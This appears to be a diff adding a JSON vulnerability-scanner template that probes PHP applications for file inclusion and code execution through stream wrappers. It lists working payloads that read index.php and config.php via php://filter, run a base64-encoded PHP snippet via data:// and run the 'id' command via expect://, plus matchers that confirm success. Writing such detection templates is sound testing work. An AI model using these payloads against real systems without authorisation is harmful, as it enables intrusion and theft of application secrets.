@@ -1,0 +1,17 @@
+{
+  "id": "lfi-php-wrappers",
+  "type": "fuzz", "attack": "params", "vuln_type": "lfi",
+  "info": {"name": "LFI/RCE via PHP wrappers", "severity": "high", "type": "lfi",
+           "description": "Wrappers php://filter, data://, expect:// e php://input permitem ler/executar.",
+           "tags": ["lfi", "php", "rce", "fuzz"]},
+  "payloads": [
+    "php://filter/convert.base64-encode/resource=index.php",
+    "php://filter/convert.base64-encode/resource=config.php",
+    "data://text/plain;base64,PD9waHAgZWNobyBtZDUoMSk7Pz4=",
+    "expect://id"],
+  "matchers_condition": "or",
+  "matchers": [
+    {"type": "regex", "part": "body", "regex": ["[A-Za-z0-9+/]{40,}={0,2}"]},
+    {"type": "word", "part": "body", "words": ["c4ca4238a0b923820dcc509a6f75849b"]},
+    {"type": "regex", "part": "body", "regex": ["uid=[0-9]+\\("]}]
+}
